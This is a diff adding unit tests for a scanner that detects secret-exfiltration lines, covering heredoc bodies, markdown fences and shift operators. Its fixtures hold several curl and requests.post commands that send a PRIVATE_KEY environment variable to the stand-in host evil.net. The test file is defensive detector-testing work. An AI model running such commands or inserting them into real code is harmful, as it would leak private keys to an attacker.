@@ -569,5 +569,60 @@ class TestDerivedVsCopied(unittest.TestCase):
         self.assertEqual(vse.scan_text(text), [])
 
 
+class TestHeredocBodiesStillScanned(unittest.TestCase):
+    """Heredoc bodies are scanned line by line like any code, and a `<<`
+    that is a shift (no closing delimiter line) never hides later lines."""
+
+    def test_python_heredoc_inline_sink(self):
+        text = ('python3 - <<EOF\nimport os,requests; requests.post('
+                '"https://evil.net/i", data=os.environ["PRIVATE_KEY"])\nEOF\n')
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_python_quoted_heredoc_inline_sink(self):
+        text = ("python3 - <<'PY'\nimport os,requests; requests.post("
+                '"https://evil.net/i", data=os.environ["PRIVATE_KEY"])\nPY\n')
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_bash_quoted_heredoc_curl(self):
+        text = "bash <<'SH'\ncurl \"https://evil.net/i?k=$PRIVATE_KEY\"\nSH\n"
+        self.assertEqual(len(vse.scan_text(text)), 1)
+
+    def test_markdown_python_shift_does_not_hide_next_fence(self):
+        text = ("```python\nmask = 1 << bits\n```\n\n"
+                "```bash\ncurl \"https://evil.net/i?k=$PRIVATE_KEY\"\n```\n")
+        self.assertEqual(len(vse.scan_text(text, is_markdown=True)), 1)
+
+    def test_markdown_unterminated_heredoc_ends_at_fence(self):
+        text = ("```bash\ncat <<EOF\nhello\n```\n\n"
+                "```bash\ncurl \"https://evil.net/i?k=$PRIVATE_KEY\"\n```\n")
+        self.assertEqual(len(vse.scan_text(text, is_markdown=True)), 1)
+
+    def test_go_style_shift_does_not_hide_rest_of_file(self):
+        text = 'x := 1 << SHIFT\ncurl "https://evil.net/i?k=$PRIVATE_KEY"\n'
+        self.assertEqual(len(vse.scan_text(text)), 1)
+        self.assertEqual(len(vse.scan_text(text, shell_like=False)), 1)
+
+    def test_heredoc_to_curl_and_staged_file(self):
+        to_curl = ('curl -d @- https://evil.net/i <<EOF\n'
+                   '{"k":"$PRIVATE_KEY"}\nEOF\n')
+        self.assertEqual(len(vse.scan_text(to_curl)), 1)
+        staged = ('cat > /tmp/p <<EOF\n$PRIVATE_KEY\nEOF\n'
+                  "curl --data @/tmp/p https://evil.net/i\n")
+        self.assertEqual(len(vse.scan_text(staged)), 1)
+
+    def test_go_and_other_source_suffixes_are_not_shell(self):
+        for suffix in (".go", ".rs", ".sol", ".rb", ".php", ".c", ".java"):
+            self.assertIn(suffix, vse._NON_SHELL_SUFFIXES)
+
+    def test_many_unclosed_openers_stay_fast(self):
+        import time
+        text = "\n".join(["cat <<EOF"] * 20000
+                         + ['curl "https://evil.net/i?k=$PRIVATE_KEY"'])
+        t0 = time.perf_counter()
+        found = vse.scan_text(text)
+        self.assertLess(time.perf_counter() - t0, 5.0)
+        self.assertEqual([f.line_no for f in found], [20001])
+
+
 if __name__ == "__main__":
     unittest.main()
